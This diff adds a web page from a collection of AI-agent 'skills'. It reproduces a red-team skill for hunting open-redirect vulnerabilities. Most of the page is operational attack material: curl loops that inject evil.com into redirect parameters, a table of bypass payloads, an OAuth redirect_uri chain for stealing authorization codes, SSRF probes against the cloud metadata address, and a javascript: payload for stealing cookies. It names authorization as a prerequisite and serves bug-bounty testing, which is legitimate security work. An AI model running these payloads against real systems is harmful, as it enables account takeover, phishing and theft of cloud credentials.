@@ -1,0 +1,127 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Open Redirect — all types including low-impact, chained to OAuth token theft → ATO, phishing chains. URL parameter manipulation, JavaScript redirect, meta refresh, header injection. Use when hunting redirect bugs or">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-OPEN-REDIRECT — Open Redirect · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-OPEN-REDIRECT — Open Redirect</h1>
+<p class="lede">Hunt Open Redirect — all types including low-impact, chained to OAuth token theft → ATO, phishing chains. URL parameter manipulation, JavaScript redirect, meta refresh, header injection. Use when hunting redirect bugs or</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-open-redirect-c2cc8bc213/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-open-redirect-c2cc8bc213-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-open-redirect/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-open-redirect/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><p>Use when the target has any redirect parameter — ?url=, ?next=, ?redirect=, ?return=, ?redirect<em>uri=, or similar — on login/logout flows, OAuth authorization endpoints, language switchers, payment redirects, or any parameter that controls where the user is sent after an action. Open redirect alone is Low on most programs, but becomes Critical when chained to OAuth token theft (redirect</em>uri bypass) or SSRF escalation. Every OAuth authorization endpoint with a configurable redirect_uri is the highest-value target.</p><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>gf</code>, <code>nuclei</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+COLLAB=&quot;https://evil.com&quot;
+cat recon/$TARGET/redirect-candidates.txt | qsreplace &quot;$COLLAB&quot; | while read url; do
+  LOC=$(curl --max-time 30 --connect-timeout 10 -s -I --max-redirs 0 &quot;$url&quot; | grep -i &quot;^location:&quot;)
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; --max-redirs 0 &quot;$url&quot;)
+  [ -n &quot;$LOC&quot; ] &amp;&amp; echo &quot;$STATUS | $LOC | $url&quot;
+done</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>Open redirect alone is Low. Chained to OAuth = Critical (ATO).</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>Open redirect → OAuth auth code theft</strong> — redirect_uri contains open redirect on trusted domain → auth code sent to attacker → ATO</li><li><strong>Open redirect → phishing</strong> — users trust the URL because it starts with target.com</li><li><strong>Open redirect → SSRF escalation</strong> — if redirect followed server-side → SSRF</li><li><strong>Open redirect → session fixation</strong> — force user to login endpoint with pre-set session</li></ul><hr><h4>Attack Surface Signals</h4><pre><code>?redirect=
+?next=
+?url=
+?return=
+?returnTo=
+?continue=
+?dest=
+?destination=
+?go=
+?forward=
+?location=
+?target=
+?redir=
+?redirect_uri=
+?callback=
+?checkout_url=
+?success_url=
+?cancel_url=
+/logout?returnTo=
+/login?next=
+/sso?callback=</code></pre><hr><h4>Bypass Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Technique</th><th scope="col" style="text-align:left">Payload</th></tr></thead><tbody><tr><td style="text-align:left">Basic</td><td style="text-align:left"><code>https://evil.com</code></td></tr><tr><td style="text-align:left">Protocol relative</td><td style="text-align:left"><code>//evil.com</code></td></tr><tr><td style="text-align:left">Backslash bypass</td><td style="text-align:left"><code>/\\evil.com</code></td></tr><tr><td style="text-align:left">At-sign confusion</td><td style="text-align:left"><code>https://target.com@evil.com</code></td></tr><tr><td style="text-align:left">Double slash</td><td style="text-align:left"><code>//evil.com/%2F..</code></td></tr><tr><td style="text-align:left">URL encoding</td><td style="text-align:left"><code>%2Fevil.com</code></td></tr><tr><td style="text-align:left">Null byte</td><td style="text-align:left"><code>evil.com%00target.com</code></td></tr><tr><td style="text-align:left">Whitespace</td><td style="text-align:left"><code>evil.com%09</code> or <code>%20</code></td></tr><tr><td style="text-align:left">JavaScript URI</td><td style="text-align:left"><code>javascript:window.location=&#x27;https://evil.com&#x27;</code></td></tr><tr><td style="text-align:left">Data URI</td><td style="text-align:left"><code>data:text/html,&lt;script&gt;window.location=&#x27;https://evil.com&#x27;&lt;/script&gt;</code></td></tr><tr><td style="text-align:left">Subdomain</td><td style="text-align:left"><code>https://target.com.evil.com</code></td></tr><tr><td style="text-align:left">Fragment</td><td style="text-align:left"><code>https://evil.com#.target.com</code></td></tr></tbody></table></div><hr><h4>Common Root Causes</h4><ol><li><strong>Parameter whitelist without validation</strong> — Developers maintain a list of redirect parameters (<code>url</code>, <code>next</code>, <code>return</code>) but only validate that the parameter <em>exists</em>, not its value.</li><li><strong>User-friendly redirect features</strong> — Post-login redirect, logout redirect, and language-switching features all need to redirect to user-controlled destinations.</li><li><strong>Third-party OAuth/SAML libraries</strong> — Many auth libraries allow configuring <code>redirect_uri</code> validation loosely (prefix match, suffix match, wildcard) that match attacker-controlled subdomains.</li><li><strong>SSO implementation shortcuts</strong> — Developers configure <code>redirect_uri</code> to accept the current request Host header, enabling Host-header-based open redirects.</li><li><strong>Assume-JSON-bodies-are-safe</strong> — POST-based redirect parameters in API requests frequently skip validation that GET-based redirects enforce.</li><li><strong>Fragment and linefeed handling</strong> — URL parsers disagree on what constitutes the end of a URL; newlines and carriage returns can break out of URL validation.</li></ol><h4>Real Examples</h4><p><strong>Scenario A — OAuth redirect_uri Wildcard → 1-Click ATO</strong> A ride-sharing platform&#x27;s OAuth implementation accepted <code>redirect_uri</code> values matching <code>*.uberinternal.com</code>. An attacker found a dangling subdomain at <code>support.uberinternal.com</code> that could be claimed. By crafting an authorize URL with <code>redirect_uri=https://support.uberinternal.com/oauth-callback</code>, an attacker could intercept the auth code of any user who clicked the link, exchange it for an access token, and achieve full account takeover. Impact: Critical — complete user account takeover via a single crafted link.</p><p><strong>Scenario B — Logout Redirect in Password Reset Email → Session Hijack</strong> A major e-commerce platform&#x27;s password reset email contained a logout link with a <code>redirect_to</code> parameter: <code>https://target.com/logout?redirect_to=https://target.com/reset-complete</code>. The <code>redirect_to</code> parameter accepted any URL, including <code>https://evil.com</code>. An attacker who could intercept the reset email (via email compromise or MitM) could modify the redirect target. After the victim reset their password, they were redirected to the attacker&#x27;s site with the new session cookie still valid for cross-origin exfiltration. Impact: session hijack post-password-reset.</p><h4>Step-by-Step Hunting Methodology</h4><h5>Phase 1 — Discover Redirect Parameters</h5><pre><code class="language-bash"># Extract all redirect candidates from crawl
+cat recon/$TARGET/urls.txt | gf redirect &gt; recon/$TARGET/redirect-candidates.txt
+wc -l recon/$TARGET/redirect-candidates.txt
+
+# Less common param names
+grep -E &quot;(\?|&amp;)(return|next|dest|go|forward|location|to|jump|target|out|link|logout)&quot; \
+  recon/$TARGET/urls.txt &gt;&gt; recon/$TARGET/redirect-candidates.txt</code></pre><h5>Phase 2 — Basic Test</h5><pre><code class="language-bash">COLLAB=&quot;https://evil.com&quot;
+cat recon/$TARGET/redirect-candidates.txt | qsreplace &quot;$COLLAB&quot; | while read url; do
+  LOC=$(curl --max-time 30 --connect-timeout 10 -s -I --max-redirs 0 &quot;$url&quot; | grep -i &quot;^location:&quot;)
+  STATUS=$(curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; --max-redirs 0 &quot;$url&quot;)
+  [ -n &quot;$LOC&quot; ] &amp;&amp; echo &quot;$STATUS | $LOC | $url&quot;
+done</code></pre><h5>Phase 3 — Bypass Techniques</h5><pre><code class="language-bash">BASE_URL=&quot;https://$TARGET/redirect?url=&quot;
+PAYLOADS=(
+  &quot;https://evil.com&quot;
+  &quot;//evil.com&quot;
+  &quot;/\\evil.com&quot;
+  &quot;https://$TARGET@evil.com&quot;
+  &quot;https://evil.com%23.$TARGET&quot;
+  &quot;https://evil.com%09&quot;
+)
+for P in &quot;${PAYLOADS[@]}&quot;; do
+  LOC=$(curl --max-time 30 --connect-timeout 10 -s -I --max-redirs 0 &quot;${BASE_URL}${P}&quot; | grep -i &quot;^location:&quot;)
+  echo &quot;$P → $LOC&quot;
+done</code></pre><h5>Phase 4 — OAuth Chain Test</h5><pre><code class="language-bash"># If target has OAuth, check if redirect_uri accepts open redirect
+grep -i &quot;oauth\|authorize\|redirect_uri&quot; recon/$TARGET/urls.txt | head -20
+
+# Construct OAuth URL with open redirect as redirect_uri
+# Normal: redirect_uri=https://target.com/callback
+# Attack: redirect_uri=https://target.com/redirect?url=https://evil.com
+OAUTH_URL=&quot;https://$TARGET/oauth/authorize&quot;
+curl --max-time 30 --connect-timeout 10 -sv &quot;$OAUTH_URL?response_type=code&amp;client_id=CLIENT_ID&amp;redirect_uri=https://$TARGET/redirect%3Furl%3Dhttps%3A%2F%2Fevil.com&quot; 2&gt;&amp;1 | grep -i &quot;location:&quot;</code></pre><h5>Phase 5 — Server-Side Redirect (SSRF escalation)</h5><pre><code class="language-bash"># If the app fetches the redirect target server-side (302 fetch follow)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/proxy?url=https://evil.com/redirect-to-169.254.169.254/latest/meta-data/&quot;
+
+# Or: if app makes HTTP request to the redirect destination
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/fetch?url=http://169.254.169.254/latest/meta-data/&quot; \
+  -H &quot;Cookie: $SESSION&quot;</code></pre><hr><h4>Automation</h4><pre><code class="language-bash"># openredirex
+pip3 install openredirex
+openredirex -l recon/$TARGET/redirect-candidates.txt -p evil.com
+
+# nuclei
+nuclei -u https://$TARGET -t redirect/ -severity medium,high
+
+# gf + qsreplace
+cat recon/$TARGET/urls.txt | gf redirect | qsreplace &quot;https://evil.com&quot; | \
+  xargs -I{} curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code} %{redirect_url}\n&quot; --max-redirs 0 {}</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Open redirect finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Any open redirect</td><td style="text-align:left">OAuth redirect_uri bypass</td><td style="text-align:left">Auth code theft → ATO</td></tr><tr><td style="text-align:left">Any open redirect</td><td style="text-align:left">Phishing URL with target domain</td><td style="text-align:left">Social engineering</td></tr><tr><td style="text-align:left">Server-side redirect</td><td style="text-align:left">SSRF via followed redirect</td><td style="text-align:left">Internal service access</td></tr><tr><td style="text-align:left">Logout redirect</td><td style="text-align:left">Session fixation</td><td style="text-align:left">Force login with known session</td></tr></tbody></table></div><hr><h4>Validation</h4><p>✅ Location header in response points to evil.com (your controlled domain) ✅ Browser follows redirect to attacker-controlled page</p><p><strong>Severity:</strong></p><ul><li>Redirect alone: Low (most programs)</li><li>Chains to OAuth code theft → ATO: High/Critical</li><li>Chains to phishing with brand name: Low-Medium</li><li>Server-side → SSRF: High</li></ul><h4>Pitfalls</h4><ul><li><strong>Open redirect alone is Low</strong> — most bug bounty programs pay Low for open redirect without chaining to OAuth/ATO.</li><li><strong>javascript: scheme in redirect</strong> — <code>javascript:alert(1)</code> in a redirect parameter is XSS, not open redirect. Distinguish the two.</li><li><strong>CRLF injection in redirect</strong> — <code>%0d%0a</code> in redirect parameter enables header injection. This is higher impact than open redirect.</li><li><strong>Meta refresh redirect</strong> — <code>&lt;meta http-equiv=&quot;refresh&quot;&gt;</code> redirect is harder to exploit than 3xx. Document the attack scenario (phishing, not automated).</li></ul><hr><h4>Verification</h4><ul><li>The response must carry a <code>Location:</code> header to the attacker host, captured with <code>--max-redirs 0</code>.</li><li>Meta-refresh or JavaScript redirects require a browser PoC to count.</li><li>The exact URL, redirect target, and full response headers are recorded beneath <code>${OUTPUT_DIR:-./output}</code>.</li></ul><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-oauth</code></strong> — Open redirect on an OAuth <code>redirect_uri</code> turns a Low finding into Critical ATO. Chain primitive: <code>redirect_uri=https://target.com/redirect?url=https://evil.com</code> → auth code lands on evil.com → exchange for token → ATO.</li><li><strong><code>hunt-ssrf</code></strong> — If the 302 redirect is followed <em>server-side</em> (image proxy, link preview), open redirect becomes SSRF. Chain primitive: server-side URL fetcher follows 302 from attacker host to <code>http://169.254.169.254/latest/meta-data/</code> → cloud creds.</li><li><strong><code>hunt-ato</code></strong> — Password reset links that include an open redirect in the return URL leak the token. Chain primitive: reset email contains <code>https://target.com/reset?token=X&amp;redirect=https://evil.com</code> → token exfil via Referer or redirect.</li><li><strong><code>hunt-xss</code></strong> — <code>javascript:</code> protocol in redirect parameters creates a single-click XSS. Chain primitive: <code>?redirect=javascript:alert(document.cookie)</code> → session cookie theft without server-side injection.</li><li><strong><code>hunt-host-header</code></strong> — Open redirect via Host header injection overlaps with this class. Chain primitive: Host: evil.com → server builds redirect Location from Host → victim redirected to attacker host.</li><li><strong><code>security-arsenal</code></strong> — Load the Open Redirect Bypass Table: protocol-relative <code>//evil.com</code>, backslash <code>\\evil.com</code>, at-sign <code>@evil.com</code>, double-slash encoding, null byte, whitespace injection, data: URI.</li><li><strong><code>triage-validation</code></strong> — Apply the Pre-Severity Gate. A standalone open redirect is Low on most programs. Only file at High+ when you demonstrate a chain (OAuth token theft, session fixation, SSRF escalation).</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-open-redirect">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-open-redirect</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 579a9354669e51d40452cb1917c3470492c77afcc3f41230025c525e59423f25</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
